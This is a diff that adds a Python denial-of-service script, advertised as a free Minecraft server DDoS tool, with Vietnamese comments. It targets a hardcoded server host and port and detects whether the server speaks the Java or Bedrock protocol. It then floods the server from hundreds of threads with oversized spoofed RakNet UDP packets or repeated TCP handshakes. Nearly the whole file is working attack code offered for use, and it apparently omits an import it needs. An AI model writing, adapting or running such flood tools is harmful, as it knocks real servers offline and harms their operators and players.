@@ -1,0 +1,195 @@
+---------ddos server minecraft full free------------
+
+# open: python ddos_oliver.py <threads> <duration>
+
+import socket
+import threading
+import random
+import time
+import sys
+import os
+
+TARGET_HOST = "play.olivercraft.ggff.net"
+TARGET_PORT = 25079
+THREADS = 300
+DURATION = 120
+
+stop_event = threading.Event()
+
+MAGIC = bytes.fromhex('00ffff00fefefefefdfdfdfd12345678')
+MAX_PAYLOAD = 65000
+
+# ---------- GÓI TIN BEDROCK (UDP RakNet) ----------
+def bedrock_ping():
+    packet = b'\x01'
+    packet += int(time.time() * 1000).to_bytes(8, 'big')
+    packet += MAGIC
+    packet += random.getrandbits(64).to_bytes(8, 'big')
+    packet += os.urandom(MAX_PAYLOAD - len(packet))
+    return packet
+
+def bedrock_open_conn_1():
+    packet = b'\x05' + MAGIC + b'\x04'
+    packet += os.urandom(MAX_PAYLOAD - len(packet))
+    return packet
+
+def bedrock_open_conn_2():
+    packet = b'\x07' + MAGIC
+    packet += random.getrandbits(16).to_bytes(2, 'big')
+    packet += random.getrandbits(64).to_bytes(8, 'big')
+    packet += os.urandom(MAX_PAYLOAD - len(packet))
+    return packet
+
+def bedrock_conn_request():
+    packet = b'\x09'
+    packet += random.getrandbits(64).to_bytes(8, 'big')
+    packet += int(time.time() * 1000).to_bytes(8, 'big')
+    packet += b'\x00'
+    packet += os.urandom(MAX_PAYLOAD - len(packet))
+    return packet
+
+def bedrock_datagram():
+    packet = b'\x84'
+    packet += random.getrandbits(24).to_bytes(3, 'big')
+    packet += b'\x00' + b'\x00' * 8
+    packet += os.urandom(MAX_PAYLOAD - len(packet))
+    return packet
+
+def bedrock_incompatible():
+    packet = b'\x19' + b'\x0a' + MAGIC
+    packet += random.getrandbits(64).to_bytes(8, 'big')
+    packet += os.urandom(MAX_PAYLOAD - len(packet))
+    return packet
+
+BEDROCK_BUILDERS = [
+    bedrock_ping, bedrock_open_conn_1, bedrock_open_conn_2,
+    bedrock_conn_request, bedrock_datagram, bedrock_incompatible
+]
+
+# ---------- GÓI TIN JAVA (TCP Minecraft) ----------
+def build_java_handshake(host, port):
+    host_bytes = host.encode('utf-8')
+    packet = b'\x00\x2f'
+    packet += bytes([len(host_bytes)]) + host_bytes
+    packet += port.to_bytes(2, 'big')
+    packet += b'\x01'
+    length = len(packet)
+    varint = b''
+    while True:
+        byte = length & 0x7F
+        length >>= 7
+        if length:
+            varint += bytes([byte | 0x80])
+        else:
+            varint += bytes([byte])
+            break
+    return varint + packet
+
+JAVA_STATUS_REQUEST = b'\x01\x00'
+
+# ---------- PHÁT HIỆN GIAO THỨC ----------
+def detect_protocol():
+    # Thử TCP Java
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        s.settimeout(3)
+        s.connect((TARGET_HOST, TARGET_PORT))
+        s.send(build_java_handshake(TARGET_HOST, TARGET_PORT))
+        s.send(JAVA_STATUS_REQUEST)
+        data = s.recv(1024)
+        s.close()
+        if data:
+            return "java"
+    except:
+        pass
+    # Thử UDP Bedrock
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.settimeout(3)
+        s.sendto(bedrock_ping(), (TARGET_HOST, TARGET_PORT))
+        data, _ = s.recvfrom(2048)
+        s.close()
+        if data:
+            return "bedrock"
+    except:
+        pass
+    return "unknown"
+
+# ---------- FLOOD ----------
+def flood_udp():
+    end_time = time.time() + DURATION
+    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    try:
+        sock.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 4 * 1024 * 1024)
+    except:
+        pass
+    sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+    while not stop_event.is_set() and time.time() < end_time:
+        try:
+            builder = random.choice(BEDROCK_BUILDERS)
+            payload = builder()
+            for _ in range(3):
+                sock.sendto(payload, (TARGET_HOST, TARGET_PORT))
+        except:
+            pass
+    sock.close()
+
+def flood_tcp():
+    end_time = time.time() + DURATION
+    while not stop_event.is_set() and time.time() < end_time:
+        try:
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(3)
+            s.connect((TARGET_HOST, TARGET_PORT))
+            s.send(build_java_handshake(TARGET_HOST, TARGET_PORT))
+            s.send(JAVA_STATUS_REQUEST)
+            s.recv(1024)
+            s.close()
+        except:
+            pass
+
+# ---------- MAIN ----------
+def signal_handler(sig, frame):
+    print("\n[!] Ctrl+C - dừng tất cả luồng")
+    stop_event.set()
+
+signal.signal(signal.SIGINT, signal_handler)
+
+def main():
+    global THREADS, DURATION
+    if len(sys.argv) >= 2:
+        THREADS = int(sys.argv[1])
+    if len(sys.argv) >= 3:
+        DURATION = int(sys.argv[2])
+
+    print(f"[*] Mục tiêu: {TARGET_HOST}:{TARGET_PORT}")
+    print("[*] Đang phát hiện giao thức...")
+    proto = detect_protocol()
+    print(f"[*] Giao thức: {proto.upper()}")
+
+    target_func = flood_udp if proto in ("bedrock", "unknown") else flood_tcp
+    if proto == "unknown":
+        print("[!] Không phát hiện được, mặc định flood UDP Bedrock")
+
+    print(f"[*] Bắt đầu {THREADS} luồng trong {DURATION}s | Ctrl+C để dừng")
+
+    threads = []
+    for _ in range(THREADS):
+        t = threading.Thread(target=target_func)
+        t.daemon = True
+        t.start()
+        threads.append(t)
+
+    try:
+        for t in threads:
+            t.join()
+    except KeyboardInterrupt:
+        stop_event.set()
+
+    print("[*] Dừng hoàn toàn")
+    sys.exit(0)
+
+if __name__ == "__main__":
+    main()
+
+
